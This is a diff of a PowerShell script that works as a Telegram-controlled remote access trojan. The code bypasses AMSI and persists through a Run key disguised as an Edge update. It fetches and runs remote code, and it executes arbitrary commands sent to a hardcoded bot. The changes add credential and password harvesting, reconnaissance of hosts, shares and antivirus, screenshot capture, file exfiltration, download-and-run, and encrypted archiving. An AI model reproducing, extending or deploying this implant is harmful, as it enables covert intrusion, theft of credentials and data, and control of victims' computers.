@@ -1,18 +1,39 @@
-param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20,$em=0)
+param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 try{$a=[Ref].Assembly.GetType('System.Management.Automation.Amsi'+'Utils');$a.GetField('amsi'+'InitFailed','NonPublic,Static').SetValue($null,$true)}catch{}
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
 $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon4.txt'
-if(-not $em){$em=0}
-$mx=New-Object Threading.Mutex($false,"TgB1$em");if(-not $mx.WaitOne(0)){exit}
+$mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
-$o="$d\off$em"
-$off=0
-if(Test-Path $o){$off=[int](Get-Content $o)}else{try{$z=(&$CU -s --max-time 20 "$TG$tk/getUpdates?offset=-1&limit=1"|ConvertFrom-Json).result;if($z){$off=[int]$z[-1].update_id+1;$off|Set-Content $o}}catch{}}
+$o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
+function G($p){&$CU -s --max-time 180 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
+function WHO{$i=[Security.Principal.WindowsIdentity]::GetCurrent();$p=New-Object Security.Principal.WindowsPrincipal($i)
+"user: $($i.Name)`nmachine: $env:COMPUTERNAME`nadmin: $($p.IsInRole('Administrators'))`nos: $([Environment]::OSVersion.VersionString)"}
+function PRIV{$i=[Security.Principal.WindowsIdentity]::GetCurrent();($i.Groups|%{try{$_.Translate([Security.Principal.NTAccount]).Value}catch{$_.Value}}) -join "`n"}
+function SH{$a=@()
+try{$a+=(Get-CimInstance Win32_Share|%{"SHARE "+$_.Name+" "+$_.Path})}catch{}
+try{$a+=(Get-SmbMapping|%{"MAP "+$_.LocalPath+" -> "+$_.RemotePath})}catch{}
+try{$a+=(Get-NetNeighbor -AddressFamily IPv4|%{"NB "+$_.IPAddress+" "+$_.LinkLayerAddress})}catch{}
+try{$a+=(Get-NetIPConfiguration|%{"IP "+$_.InterfaceAlias+" "+$_.IPv4Address.IPAddress})}catch{}
+$a -join "`n"}
+function CFG{$a=@()
+foreach($k in 'HKLM:\SOFTWARE\ODBC\ODBC.INI','HKCU:\SOFTWARE\ODBC\ODBC.INI'){try{$a+=(Get-ChildItem $k -EA 0|%{"DSN "+$_.PSChildName})}catch{}}
+foreach($p in "$env:APPDATA","$env:LOCALAPPDATA",'C:\ProgramData'){try{Get-ChildItem $p -Recurse -File -Include *.udl,*.ini,*.cfg,*.config -EA 0|%{try{$t=Get-Content $_.FullName -Raw -EA 0;if($t -match 'password|data source'){$a+="== "+$_.FullName;$a+=($t -split "`n"|?{$_ -match 'password|source|user|server'}|%{$_.Trim()})}}catch{}}}catch{}}
+if($a){$a -join "`n"}else{'nada'}}
+function CRED{$a=@()
+try{$a+=(Get-SmbMapping|%{$_.LocalPath+" -> "+$_.RemotePath})}catch{}
+try{$a+=(Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force -EA 0|%{$_.Name})}catch{}
+try{$a+=(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName})}catch{}
+if($a){$a -join "`n"}else{'nada'}}
+function PR{$a=@();Get-Process -EA 0|%{if($_.Path){$a+="$($_.ProcessName) $($_.Id) $($_.Path)"}};$a -join "`n"}
+function SV{$a=@();Get-Service -EA 0|?{$_.Name -match 'mssql|mysql|firebird|postgres|sybase|sqlany|sqlbrowser'}|%{$a+="$($_.Name) $($_.Status)"};if($a){$a -join "`n"}else{'nada'}}
+function PT{(Get-NetTCPConnection -State Listen -EA 0|%{"$($_.LocalAddress):$($_.LocalPort)"}) -join "`n"}
+function AV{$a=@();try{$a+=(Get-CimInstance -Namespace root/SecurityCenter2 -ClassName AntiVirusProduct|%{$_.displayName+" "+$_.productState})}catch{};try{$a+=((Get-MpPreference).ExclusionPath)}catch{};if($a){$a -join "`n"}else{'nada'}}
+function US{$a=@();Get-LocalUser -EA 0|%{$a+="$($_.Name) enabled=$($_.Enabled) last=$($_.LastLogon)"};$a -join "`n"}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
@@ -21,9 +42,29 @@ foreach($u in (($r|ConvertFrom-Json).result)){
 $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
-try{$y=Invoke-Expression $x 2>&1|Out-String}catch{$y="ERR: "+$_.Exception.Message}
+try{
+if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit}
+if($x -eq 'ss'){Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force;continue}
+if($x -eq 'who'){T (WHO);continue}
+if($x -eq 'priv'){T (PRIV);continue}
+if($x -eq 'sh'){T (SH);continue}
+if($x -eq 'cfg'){T 'ok';T (CFG);continue}
+if($x -eq 'cred'){T (CRED);continue}
+if($x -eq 'pr'){T (PR);continue}
+if($x -eq 'sv'){T (SV);continue}
+if($x -eq 'pt'){T (PT);continue}
+if($x -eq 'av'){T (AV);continue}
+if($x -eq 'us'){T (US);continue}
+if($x.StartsWith('get ')){G ($x.Substring(4) -replace '"','');continue}
+if($x.StartsWith('put ')){$k=$x.Substring(4);$n=$k.IndexOf(' ');&$CU -s -o ($k.Substring($n+1) -replace '"','') $k.Substring(0,$n);T 'ok';continue}
+if($x.StartsWith('run ')){&$CU -s -o "$d\k.ps1" $x.Substring(4);Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden;T 'ok';continue}
+if($x.StartsWith('esent ')){$k=$x.Substring(6);$n=$k.IndexOf('|');T (esentutl /y /vss $k.Substring(0,$n) /d $k.Substring($n+1) 2>&1|Out-String);continue}
+if($x.StartsWith('zip ')){$k=$x.Substring(4);$n=$k.IndexOf('|');T (7zr.exe a "-p$($k.Substring($n+1))" -mhe=on "$($k.Substring(0,$n)).7z" $k.Substring(0,$n) 2>&1|Out-String);continue}
+if($x.StartsWith('sleep '){Start-Sleep $x.Substring(6);T 'dormi';continue}
+$y=Invoke-Expression $x 2>&1|Out-String
 if(-not $y){$y='(sin salida)'}
 T $y
+}catch{T ("ERR: "+$_.Exception.Message)}
 }
 Start-Sleep (Get-Random -Min 25 -Max 70)
 }
